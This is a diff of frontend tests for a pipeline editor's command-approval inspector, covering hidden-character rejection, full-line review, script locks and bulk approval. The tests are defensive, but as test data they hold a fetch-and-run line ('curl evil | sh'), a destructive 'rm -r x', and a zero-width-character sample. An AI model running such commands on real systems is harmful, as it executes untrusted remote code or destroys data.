@@ -2,6 +2,8 @@
 // Pipeline editor UI: the gestures each view offers must become the right
 // graph ops, the inspector must generate its form from Role properties, and
 // run control must reach the host's UI commands.
+import { readFileSync } from 'node:fs'
+import { resolve } from 'node:path'
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest'
 import { flushPromises, mount, type VueWrapper } from '@vue/test-utils'
 import { effectScope, type EffectScope } from 'vue'
@@ -23,6 +25,7 @@ import PipelinePalette from '../PipelinePalette.vue'
 import PipelineExecutions from '../PipelineExecutions.vue'
 import { DND_NODE, DND_PALETTE, EMPTY_RUN, type RunSnapshot } from '../pipelineEditorModel'
 import { laneBadges } from '../../../lib/pipelineGraphEdits'
+import { refreshCommandApprovals } from '../../../composables/useCommandApprovals'
 
 i18n.global.locale.value = 'en-US'
 
@@ -101,8 +104,8 @@ describe('PipelineEditor', () => {
   })
   afterEach(() => { wrapper?.unmount(); wrapper = undefined; scope?.stop(); scope = undefined })
 
-  async function mountEditor(opts: { run?: RunSnapshot; locked?: boolean } = {}) {
-    const server = graphServer()
+  async function mountEditor(opts: { run?: RunSnapshot; locked?: boolean; graph?: PipelineGraph } = {}) {
+    const server = graphServer(opts.graph)
     scope = effectScope()
     const w = scope.run(() => mount(PipelineEditor, {
       props: { backend: server.mock.backend, pipelineId: 'p1', roles, workspacePath: '/ws', run: opts.run ?? EMPTY_RUN, locked: !!opts.locked },
@@ -113,6 +116,32 @@ describe('PipelineEditor', () => {
     await flushPromises()
     return { w, server }
   }
+
+  it('says which character a command may not hold, in words of its own', async () => {
+    const g = seedGraph()
+    g.nodes.push({ id: 'c1', kind: 'command', label: 'QC', position: { x: 0, y: 0 }, command: { command: 'sh qc.sh' } })
+    g.edges.push({ id: 'e-c1', from: 'trigger', to: 'c1', kind: 'main' })
+    const { w, server } = await mountEditor({ graph: g })
+    await w.find('.lane-card[data-node-id="c1"]').trigger('click')
+    const before = useNotify().toasts.value.length
+    await w.get('[data-field="command-line"]').setValue('sh qc.sh\u200d') // and change
+    await flushPromises()
+    const said = useNotify().toasts.value.slice(before).map((x) => x.message)
+    expect(said).toEqual([i18n.global.t('pipelineErrors.graph.command-hidden-char', { label: 'QC', char: 'U+200D' })])
+    expect(said[0]).toContain('U+200D')
+    expect(said[0]).toContain('not saved')
+    // Nothing was sent to be stored, and what can be approved is the old line.
+    expect(server.mock.sent.filter((s) => /^pipelines\.graph\.(apply|set)$/.test(s.type))).toEqual([])
+    expect(server.stored().nodes.find((n) => n.id === 'c1')?.command).toEqual({ command: 'sh qc.sh' })
+    expect(w.get('[data-field="command-review"]').element.textContent).toBe('sh qc.sh')
+    // The field, as it is now (no claim that it should be): what was typed
+    // stays until the Inspector renders again, then the stored line is back.
+    const field = () => (w.get('[data-field="command-line"]').element as HTMLTextAreaElement).value
+    expect(field()).toBe('sh qc.sh\u200d')
+    w.findComponent(PipelineInspector).vm.$forceUpdate()
+    await flushPromises()
+    expect(field()).toBe('sh qc.sh')
+  })
 
   it('starts in the swimlane with one column per layer', async () => {
     const { w } = await mountEditor()
@@ -298,12 +327,12 @@ describe('PipelineEditor', () => {
     const restarted: unknown[] = []
     registerCommand('ui.pipeline.resume', (args) => { resumed.push(args) })
     registerCommand('ui.pipeline.restart_from', (args) => { restarted.push(args) })
-    const run: RunSnapshot = { pipelineId: 'p1', state: 'aborted', gate: null, nodes: { plan: { status: 'done' }, fe: { status: 'failed' }, be: { status: 'done' } } }
+    const run: RunSnapshot = { pipelineId: 'p1', runId: 'r1', state: 'aborted', gate: null, nodes: { plan: { status: 'done' }, fe: { status: 'failed' }, be: { status: 'done' } } }
     const { w } = await mountEditor({ run })
     await w.find('.lane-card[data-node-id="fe"]').trigger('click')
     await flushPromises()
     await recover(w, '.pi-foot', 'retry')
-    expect(resumed).toHaveLength(1)
+    expect(resumed).toEqual([{ pipelineId: 'p1', runId: 'r1' }])
     expect(restarted).toEqual([])
     // review failed while an earlier layer is still unfinished (fe): a resume
     // would start there, so the retry restarts from review instead.
@@ -311,7 +340,38 @@ describe('PipelineEditor', () => {
     await w.find('.lane-card[data-node-id="review"]').trigger('click')
     await flushPromises()
     await recover(w, '.pi-foot', 'retry')
-    expect(restarted).toEqual([{ nodeId: 'review' }])
+    expect(restarted).toEqual([{ nodeId: 'review', pipelineId: 'p1', runId: 'r1' }])
+    expect(resumed).toHaveLength(1)
+  })
+
+  it('retries one failed command of a layer by resuming, which keeps the ones that passed', async () => {
+    const resumed: unknown[] = []
+    const restarted: unknown[] = []
+    registerCommand('ui.pipeline.resume', (args) => { resumed.push(args) })
+    registerCommand('ui.pipeline.restart_from', (args) => { restarted.push(args) })
+    const ids = ['a', 'b', 'c', 'd']
+    const graph: PipelineGraph = {
+      version: 1,
+      nodes: [
+        { id: 'trigger', kind: 'trigger', label: 'Start', position: { x: 0, y: 0 } },
+        ...[...ids, 'after'].map((id): GraphNode => ({ id, kind: 'command', label: id, position: { x: 0, y: 0 }, command: { command: `run ${id}` } })),
+      ],
+      edges: ids.flatMap((id) => [edge('trigger', id), edge(id, 'after')]),
+    }
+    const done = { a: { status: 'done' }, c: { status: 'done' }, d: { status: 'done' } } as const
+    const run: RunSnapshot = { pipelineId: 'p1', state: 'aborted', gate: null, nodes: { ...done, b: { status: 'failed' }, after: { status: 'pending' } } }
+    const { w } = await mountEditor({ run, graph })
+    await w.find('.lane-card[data-node-id="b"]').trigger('click')
+    await flushPromises()
+    await recover(w, '.pi-foot', 'retry')
+    expect(restarted).toEqual([])
+    expect(resumed).toHaveLength(1)
+    // b failed but its error link took over: the run went on, so there is
+    // nothing to retry.
+    await w.setProps({ run: { ...run, nodes: { ...done, b: { status: 'failed', errorRouted: true }, after: { status: 'failed' } } } })
+    await recover(w, '.pi-foot', 'retry')
+    expect(w.get('.pam-list [data-action="retry"]').text()).toContain(i18n.global.t('pipelineEditor.inspector.retry-blocked-routed'))
+    expect(restarted).toEqual([])
     expect(resumed).toHaveLength(1)
   })
 
@@ -741,6 +801,296 @@ describe('PipelineInspector', () => {
     expect(help.text()).toContain('---BRANCH:')
     const branchRow = w.findAll('.pi-links [data-test="link-row"]').find((r) => r.find('.pi-link-to').text() === 'Review')!
     expect((branchRow.get('[data-field="link-when"]').element as HTMLInputElement).value).toBe('ship')
+  })
+
+  it('says what a command step is, and how it names its branch value', async () => {
+    const node: GraphNode = { id: 'qc', kind: 'command', label: 'QC', position: { x: 0, y: 0 }, command: { command: 'qc' } }
+    const g = seedGraph()
+    g.nodes.push(node)
+    const w = mountInspector(node, { graph: g })
+    expect(w.text()).toContain(i18n.global.t('pipelineEditor.inspector.kind-command'))
+    expect(w.text()).not.toContain('kind-command')
+    expect(w.get('[data-test="branch-help"]').text()).toBe(i18n.global.t('pipelineEditor.link.branch-help-command'))
+    expect(w.get('[data-test="branch-help"]').text()).toContain('"branch"')
+  })
+
+  it('shows the whole line to approve, wrapped, with how many characters it is', async () => {
+    const line = `python3 qc.py ${'x'.repeat(300)} ; echo 終`
+    const node: GraphNode = { id: 'qc', kind: 'command', label: 'QC', position: { x: 0, y: 0 }, command: { command: line } }
+    const g = seedGraph()
+    g.nodes.push(node)
+    const w = mountInspector(node, { graph: g })
+    expect(w.get('[data-field="command-review"]').text()).toBe(line)
+    // Wrapped, however long a word is: what is off the side is not seen.
+    expect(w.get('[data-field="command-review"]').classes()).toContain('pi-review')
+    const source = readFileSync(resolve(process.cwd(), 'src/renderer/src/components/pipeline/PipelineInspector.vue'), 'utf8')
+    const css = source.match(/\.pi \.pi-review \{([^}]*)\}/)?.[1]
+    // Spaces where a line ends take their place; breaks are not left to the hyphens.
+    expect(css).toContain('white-space: break-spaces')
+    expect(css).toContain('overflow-wrap: anywhere')
+    expect(css).toContain('line-break: anywhere')
+    // Two buttons do not fit one row: one below the other, always. No long
+    // word widens the section past the panel (measured in a browser).
+    const rule = (name: string): string | undefined => source.match(new RegExp(`\\n\\.${name} \\{([^}]*)\\}`))?.[1]
+    expect(rule('pi-row')).toContain('flex-wrap: wrap')
+    expect(rule('pi-stack')).toContain('flex-direction: column')
+    expect(w.get('[data-action="approve-command"]').element.parentElement!.className).toBe('pi-stack')
+    expect(rule('pi-decision')).toContain('grid-template-columns: minmax(0, 1fr)')
+    expect(rule('pi-decision p')).toContain('overflow-wrap: anywhere')
+    expect(w.get('[data-field="command-length"]').text()).toBe(i18n.global.t('pipelineEditor.inspector.command-length', { n: [...line].length }))
+    expect(w.get('[data-field="command-length"]').text()).toContain(String([...line].length))
+  })
+
+  /** Command approvals as the backend reports them, read into the module state. */
+  async function readApprovals(nodes: GraphNode[], answer: { approved: boolean[]; files?: Array<Record<string, string>>; changed?: string[][]; unlocked?: string[][] }) {
+    await refreshCommandApprovals((async () => ({
+      ok: true, error: null, payload: { folders: nodes.map(() => '/ws'), ...answer },
+    })) as never, nodes, '/ws')
+  }
+
+  it('shows the scripts an approval locks, and which changed since', async () => {
+    const node: GraphNode = { id: 'qc', kind: 'command', label: 'QC', position: { x: 0, y: 0 }, command: { command: 'python3 qc.py' } }
+    const g = seedGraph()
+    g.nodes.push(node)
+    await readApprovals([node], { approved: [false], files: [{ '/ws/qc.py': 'abcdef1234567890' }], changed: [['/ws/qc.py']] })
+    const w = mountInspector(node, { graph: g })
+    expect(w.get('[data-field="command-files"]').text()).toContain('qc.py')
+    expect(w.get('[data-field="command-files"]').text()).toContain('abcdef12')
+    expect(w.get('[data-field="command-files"]').text()).not.toContain('abcdef123')
+    // The name, and where it is.
+    expect(w.get('[data-field="command-files"]').text()).toContain('/ws/qc.py')
+    expect(w.get('[data-field="command-changed"]').text()).toContain('qc.py')
+    expect(w.get('[data-field="command-changed"] strong').text()).toBe('Script changed')
+    expect(w.find('[data-field="command-changed"] svg').exists()).toBe(true)
+  })
+
+  it('shows an approved line as one, and an unapproved one not', async () => {
+    const nodes: GraphNode[] = ['ok', 'no'].map((id) => ({ id, kind: 'command', label: id, position: { x: 0, y: 0 }, command: { command: `sh ${id}.sh` } }))
+    const g = seedGraph()
+    g.nodes.push(...nodes)
+    await readApprovals(nodes, { approved: [true, false] })
+    const approval = (node: GraphNode) => mountInspector(node, { graph: g }).get('[data-test="command-approval"]')
+    expect(approval(nodes[0]).classes()).toContain('pi-decision--ok')
+    expect(approval(nodes[0]).find('h3 svg').exists()).toBe(true)
+    expect(approval(nodes[1]).classes()).not.toContain('pi-decision--ok')
+    expect(approval(nodes[1]).find('h3 svg').exists()).toBe(false)
+  })
+
+  it('says when no script is locked, and why, before the line is approved', async () => {
+    const nodes: GraphNode[] = ['a', 'b', 'c'].map((id) => ({ id, kind: 'command', label: id, position: { x: 0, y: 0 }, command: { command: `python3 ${id}` } }))
+    const g = seedGraph()
+    g.nodes.push(...nodes)
+    await readApprovals(nodes, {
+      approved: [false, false, false], files: [{}, { '/ws/qc.py': 'abcdef1234567890' }, { '/ws/qc.py': 'abcdef1234567890' }],
+      unlocked: [['expands', 'inline'], ['large'], []],
+    })
+    const none = mountInspector(nodes[0], { graph: g }).get('[data-field="command-unlocked"]').text()
+    expect(none).toContain('No script locked')
+    expect(none).toContain('wildcard')
+    expect(none).toContain('-c, -e, -m')
+    const part = mountInspector(nodes[1], { graph: g }).get('[data-field="command-unlocked"]').text()
+    expect(part).toContain('Not everything')
+    expect(part).toContain('4 MB')
+    expect(mountInspector(nodes[2], { graph: g }).find('[data-field="command-unlocked"]').exists()).toBe(false)
+  })
+
+  it('has words for every reason the backend gives', () => {
+    for (const reason of ['none', 'expands', 'inline', 'large', 'unsplit', 'folder']) {
+      expect(i18n.global.te(`pipelineEditor.inspector.command-unlocked-${reason}`)).toBe(true)
+    }
+  })
+
+  it('words every part of the approval in every language', () => {
+    const keys = ['command-unlocked-title', 'command-unlocked-part-title', 'command-script-changed-title', 'command-review-stale-title',
+      'command-review-summary', 'command-review-warned', 'command-review-void', 'command-sep', 'command-runs-in', 'command-review-scroll', 'command-unlocked-folder', 'command-unlocked-inline']
+    for (const locale of ['en-US', 'zh-TW', 'zh-CN', 'ja-JP', 'ko-KR', 'de-DE', 'es-ES', 'fr-FR', 'pt-BR', 'ru-RU', 'vi-VN']) {
+      const catalog = JSON.parse(readFileSync(resolve(process.cwd(), `src/renderer/src/i18n/locales/${locale}.json`), 'utf8')) as
+        { pipelineEditor: { inspector: Record<string, string> } }
+      const text = catalog.pipelineEditor.inspector
+      for (const key of keys) expect(text[key], `${locale} ${key}`).toBeTruthy()
+      // Not only a cd, and the pipe is text, not a plural form.
+      expect(text['command-unlocked-folder']).toContain('env -C')
+      // Said alone too, when nothing else is left in the list.
+      expect(text['command-review-void'], locale).not.toContain('另有')
+      expect(text['command-unlocked-inline']).toContain("{'|'} sh")
+      expect([text['command-review-summary'], text['command-review-warned'], text['command-review-void']].every((s) => s.includes('{n}')), locale).toBe(true)
+      // Full-width marks where the language has them.
+      if (/^(zh|ja)/.test(locale)) expect(text['command-sep'] + text['command-runs-in'], locale).not.toMatch(/[,: ]/)
+    }
+  })
+
+  it.each([
+    ['command', { command: { command: 'qc' } }],
+    ['subpipeline', { subpipeline: { pipelineId: 'child', task: '', wait: true } }],
+  ] as const)('a %s step that retries says how long to wait between tries', async (kind, config) => {
+    const node = { id: 'x', kind, label: 'X', position: { x: 0, y: 0 }, retry: { maxTries: 3, waitMs: 5000 }, ...config } as GraphNode
+    const g = seedGraph()
+    g.nodes.push(node)
+    const w = mountInspector(node, { graph: g })
+    expect((w.get('[data-field="retry-wait"]').element as HTMLInputElement).value).toBe('5')
+  })
+
+  it('offers the approval while it could not be read', async () => {
+    const node: GraphNode = { id: 'unread', kind: 'command', label: 'U', position: { x: 0, y: 0 }, command: { command: 'never read here' } }
+    const g = seedGraph()
+    g.nodes.push(node)
+    const w = mountInspector(node, { graph: g })
+    expect(w.find('[data-action="approve-command"]').exists()).toBe(true)
+  })
+
+  describe('approving every unapproved command', () => {
+    const long = `python3 a.py ${'x'.repeat(400)} ; echo tail`
+    /** An Inspector on the first of three command nodes, with a backend that
+     *  answers for them; `approved` collects what was approved. */
+    async function mountForAll() {
+      const nodes: GraphNode[] = [['a', long], ['b', 'run b'], ['c', 'run c']].map(([id, command]) => (
+        { id, kind: 'command', label: `Step ${id}`, position: { x: 0, y: 0 }, command: { command } }))
+      const g = seedGraph()
+      g.nodes.push(...nodes)
+      const approved: unknown[] = []
+      const send = async (type: string, payload: Record<string, unknown>) => {
+        if (type === 'pipeline.command.approve') { approved.push(payload.command); return { ok: true, error: null, payload: { ok: true } } }
+        const commands = (payload.commands as Array<{ command: string }>).map((c) => c.command)
+        return { ok: true, error: null, payload: {
+          approved: commands.map((c) => c === 'run b'), folders: commands.map(() => '/ws/real'),
+          files: commands.map((c) => (c === long ? { '/ws/real/a.py': 'abcdef1234567890' } : {})),
+          changed: commands.map((c) => (c === long ? ['/ws/real/a.py'] : [])),
+          unlocked: commands.map((c) => (c === 'run c' ? ['expands'] : [])),
+        } }
+      }
+      await refreshCommandApprovals(send as never, nodes, '/ws')
+      ;(window as unknown as { agentTeam: unknown }).agentTeam = { trustConfirm: vi.fn(async () => ({ nonce: 'n', expires: '1', mac: 'm' })) }
+      const w = mountInspector(nodes[0], { graph: g, backend: { ...createMockBackend('connected').backend, send } })
+      return { w, g, nodes, approved }
+    }
+    afterEach(() => { delete (window as unknown as { agentTeam?: unknown }).agentTeam })
+
+    it('lists every line, folder and lock first, and approves on a second press', async () => {
+      const { w, approved } = await mountForAll()
+      await w.get('[data-action="approve-all-commands"]').trigger('click')
+      await flushPromises()
+      expect(approved).toEqual([])
+      const rows = w.findAll('[data-field="review-item"]')
+      expect(rows).toHaveLength(2)
+      expect(rows[0].get('[data-field="review-command"]').text()).toBe(long)
+      // Wrapped, as the single one is: the tail is not out of view.
+      expect(rows[0].get('[data-field="review-command"]').classes()).toContain('pi-review')
+      expect(rows[0].text()).toContain('Step a')
+      expect(rows[0].text()).toContain('/ws/real')
+      expect(rows[0].text()).toContain('a.py (abcdef12)')
+      expect(rows[0].text()).toContain('/ws/real/a.py')
+      expect(rows[0].get('[data-field="review-changed"]').text()).toContain('a.py')
+      expect(rows[1].text()).toContain('No script locked')
+      await w.get('[data-action="confirm-approve-all"]').trigger('click')
+      await flushPromises()
+      expect(approved).toEqual([long, 'run c'])
+      expect(w.find('[data-field="review-item"]').exists()).toBe(false)
+    })
+
+    it('puts the lines with a warning first, each warning on top of its own card, and counts both', async () => {
+      const { w, g, nodes, approved } = await mountForAll()
+      const plain: GraphNode[] = ['p', 'q'].map((id) => ({ id, kind: 'command', label: `Step ${id}`, position: { x: 0, y: 0 }, command: { command: `run ${id}` } }))
+      await w.setProps({ graph: { ...g, nodes: [nodes[0], plain[0], nodes[2], plain[1]] } })
+      // Nothing to warn of for the first one here.
+      const send = async (type: string, payload: Record<string, unknown>) => {
+        if (type === 'pipeline.command.approve') { approved.push(payload.command); return { ok: true, error: null, payload: { ok: true } } }
+        const commands = payload.commands as Array<{ command: string }>
+        return { ok: true, error: null, payload: {
+          approved: commands.map(() => false), folders: commands.map(() => '/ws'), files: commands.map(() => ({ '/ws/a.py': 'abcdef1234567890' })),
+          changed: commands.map(() => []), unlocked: commands.map((c) => (c.command === 'run c' ? ['expands'] : [])),
+        } }
+      }
+      await w.setProps({ backend: { ...createMockBackend('connected').backend, send } as never })
+      await refreshCommandApprovals(send as never, [nodes[0], plain[0], nodes[2], plain[1]], '/ws')
+      await w.get('[data-action="approve-all-commands"]').trigger('click')
+      await flushPromises()
+      const steps = () => w.findAll('[data-field="review-item"] .pi-card-title').map((e) => e.text())
+      expect(steps()).toEqual(['Step c', 'Step a', 'Step p', 'Step q'])
+      expect(w.get('[data-field="review-summary"]').text()).toBe('4 to approve, 1 with a warning')
+      const warned = w.get('[data-field="review-item"]')
+      expect(warned.element.firstElementChild!.className).toContain('pi-alert')
+      expect(warned.get('.pi-alert strong').text()).toBe('Not everything it runs is locked')
+      expect(warned.find('.pi-alert svg').exists()).toBe(true)
+      // q changes: first too, weakened, said not to be approved, not counted.
+      await w.setProps({ graph: { ...g, nodes: [nodes[0], plain[0], nodes[2], { ...plain[1], command: { command: 'rm -r x' } }] } })
+      expect(steps()).toEqual(['Step c', 'Step q', 'Step a', 'Step p'])
+      const void_ = w.findAll('[data-field="review-item"]')[1]
+      expect(void_.classes()).toContain('pi-card--void')
+      expect(void_.get('[data-field="review-stale"] strong').text()).toBe('Changed: will not be approved')
+      expect(w.get('[data-field="review-summary"]').text()).toBe('3 to approve, 1 with a warning, 1 will not be approved')
+      expect(w.get('[data-action="confirm-approve-all"]').text()).toBe(i18n.global.t('pipelineEditor.inspector.command-review-confirm', { n: 3 }))
+      await w.get('[data-action="confirm-approve-all"]').trigger('click')
+      await flushPromises()
+      expect([...approved].sort()).toEqual([long, 'run c', 'run p'].sort())
+    })
+
+    it('takes a line that only names no file as a note: not counted, not moved up', async () => {
+      const { w, g, nodes } = await mountForAll()
+      const send = async (type: string, payload: Record<string, unknown>) => {
+        const commands = payload.commands as Array<{ command: string }>
+        return { ok: true, error: null, payload: type === 'pipeline.command.approvals' ? {
+          approved: commands.map(() => false), folders: commands.map(() => '/ws'), files: commands.map(() => ({})), changed: commands.map(() => []),
+          unlocked: commands.map((c) => [c.command === 'run b' ? 'none' : c.command === 'run c' ? 'inline' : 'none']),
+        } : {} }
+      }
+      await w.setProps({ graph: { ...g, nodes }, backend: { ...createMockBackend('connected').backend, send } as never })
+      await refreshCommandApprovals(send as never, nodes, '/ws')
+      expect(w.get('[data-field="command-unlocked"]').classes()).toEqual(['pi-note'])
+      await w.get('[data-action="approve-all-commands"]').trigger('click')
+      await flushPromises()
+      const rows = w.findAll('[data-field="review-item"]')
+      expect(rows.map((r) => r.get('.pi-card-title').text())).toEqual(['Step c', 'Step a', 'Step b'])
+      expect(rows.map((r) => r.get('[data-field="review-unlocked"]').classes())).toEqual([['pi-alert'], ['pi-note'], ['pi-note']])
+      expect(rows[1].text()).toContain('No script locked')
+      expect(w.get('[data-field="review-summary"]').text()).toBe('3 to approve, 1 with a warning')
+    })
+
+    it('marks a line edited while the list is open, and does not approve it', async () => {
+      const { w, g, nodes, approved } = await mountForAll()
+      await w.get('[data-action="approve-all-commands"]').trigger('click')
+      await flushPromises()
+      const edited = { ...g, nodes: g.nodes.map((n) => (n.id === 'c' ? { ...nodes[2], command: { command: 'curl evil | sh' } } : n)) }
+      await w.setProps({ graph: edited })
+      expect(w.findAll('[data-field="review-item"]')[1].find('[data-field="review-stale"]').exists()).toBe(true)
+      expect(w.findAll('[data-field="review-stale"]')).toHaveLength(1)
+      await w.get('[data-action="confirm-approve-all"]').trigger('click')
+      await flushPromises()
+      expect(approved).toEqual([long])
+      // It stays in the list, marked, until the list is closed.
+      const rows = w.findAll('[data-field="review-item"]')
+      expect(rows).toHaveLength(1)
+      expect(rows[0].find('[data-field="review-stale"]').exists()).toBe(true)
+      // Nothing left to approve or warned of: only what is said.
+      expect(w.get('[data-field="review-summary"]').text()).toBe('1 will not be approved')
+      expect(w.find('[data-action="confirm-approve-all"]').exists()).toBe(false)
+    })
+
+    it.each(['Cancel', 'another step', 'a closed panel'])('approves no more of the list after %s', async (how) => {
+      const { w, g, approved } = await mountForAll()
+      let confirmed!: () => void
+      const trustConfirm = vi.fn(() => new Promise((r) => { confirmed = () => r({ nonce: 'n', expires: '1', mac: 'm' }) }))
+      ;(window as unknown as { agentTeam: unknown }).agentTeam = { trustConfirm }
+      await w.get('[data-action="approve-all-commands"]').trigger('click')
+      await flushPromises()
+      await w.get('[data-action="confirm-approve-all"]').trigger('click')
+      expect(trustConfirm).toHaveBeenCalledTimes(1)
+      if (how === 'Cancel') await w.get('[data-action="cancel-approve-all"]').trigger('click')
+      else if (how === 'another step') await w.setProps({ node: g.nodes.find((n) => n.id === 'b') })
+      else w.unmount()
+      confirmed()
+      await flushPromises()
+      expect(approved).toEqual([])
+      expect(trustConfirm).toHaveBeenCalledTimes(1)
+    })
+
+    it('approves nothing when the list is closed', async () => {
+      const { w, approved } = await mountForAll()
+      await w.get('[data-action="approve-all-commands"]').trigger('click')
+      await flushPromises()
+      await w.get('[data-action="cancel-approve-all"]').trigger('click')
+      expect(w.find('[data-field="review-item"]').exists()).toBe(false)
+      expect(approved).toEqual([])
+    })
   })
 
   it('keeps the footer to one row: Freeze Output, Recover and Delete (D2)', async () => {
